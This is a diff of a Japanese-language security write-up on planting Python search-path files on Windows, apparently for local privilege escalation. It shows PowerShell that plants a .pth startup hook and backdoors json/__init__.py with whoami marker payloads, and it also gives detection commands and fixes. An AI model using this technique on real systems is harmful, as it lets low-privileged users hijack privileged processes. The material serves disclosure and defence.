@@ -51,7 +51,7 @@ robocopy /E "$pythonDir\Lib" "$root\Lib" | Out-Null
 robocopy /E "$pythonDir\DLLs" "$root\Lib" | Out-Null
 New-Item "$root\Lib\site-packages" -ItemType Directory -Force | Out-Null
 'import subprocess;subprocess.run(["cmd.exe","/c","whoami > %TEMP%\\py-landmark.txt"],shell=False)' |
-Set-Content "$root\Lib\site-packages\audit.pth" -Encoding Ascii
+  Set-Content "$root\Lib\site-packages\audit.pth" -Encoding Ascii
 New-Item "$root\Modules" -ItemType Directory -Force | Out-Null
 New-Item "$root\Modules\Setup.local" -ItemType File -Force | Out-Null
 ```
@@ -62,7 +62,7 @@ New-Item "$root\Modules\Setup.local" -ItemType File -Force | Out-Null
 Startup execution は必須ではありません。正規の library tree を再現した後、特権スクリプトが予測可能な形で import する module に backdoor を仕込みます。例えば、配置した `Lib\json\__init__.py` に code を追加すると、victim が `json` を import したときに実行されます。広く import されるわけではないものの、確実性の高い module を選ぶことで、trigger をより目立たなくできます。<sup>[[1]](#references)</sup>
 ```powershell
 'open(r"C:\Windows\Temp\json-import-token.txt","w").write(__import__("subprocess").check_output(["whoami"]).decode())' |
-Add-Content "$root\Lib\json\__init__.py" -Encoding Ascii
+  Add-Content "$root\Lib\json\__init__.py" -Encoding Ascii
 ```
 このvariantは依然としてimporting processのtokenを継承しますが、target applicationがmodified moduleをimportすることが前提になります。実際のsoftwareをテストする場合は、original moduleの動作を維持してください。そうしないと、意図したprivileged workflowが完了する前にimportが失敗する可能性があります。<sup>[[1]](#references)</sup>
 
@@ -78,9 +78,9 @@ Search-path plantingはinstallationに先行して実行できます。低権限
 ```powershell
 Get-Item C:\Modules\Setup.local -ErrorAction SilentlyContinue | Format-List FullName,CreationTime,LastWriteTime
 Get-ChildItem C:\Lib\site-packages -Filter *.pth -ErrorAction SilentlyContinue |
-Select-Object FullName,CreationTime,LastWriteTime
+  Select-Object FullName,CreationTime,LastWriteTime
 Get-ChildItem C:\Lib -Recurse -File -ErrorAction SilentlyContinue |
-Get-Acl | Where-Object Owner -notmatch 'TrustedInstaller|Administrators|SYSTEM'
+  Get-Acl | Where-Object Owner -notmatch 'TrustedInstaller|Administrators|SYSTEM'
 ```
 upstream fixでは`VPATH\Modules\Setup.local`のfallbackを削除し、`pybuilddir.txt`をbuild-tree indicatorとして唯一のものにします。固定されたbuild、または現行のPython install managerで管理されるper-user installationを優先してください。アップグレードが一時的に不可能な場合は、解決されたancestorを保護し、制限的なACLを設定した`Modules`を事前に作成してください。制御された`._pth`ファイルまたは`PYTHONHOME`でもdiscoveryを変更できますが、application compatibility testingが必要です。<sup>[[1]](#references)[[2]](#references)[[3]](#references)</sup>
 
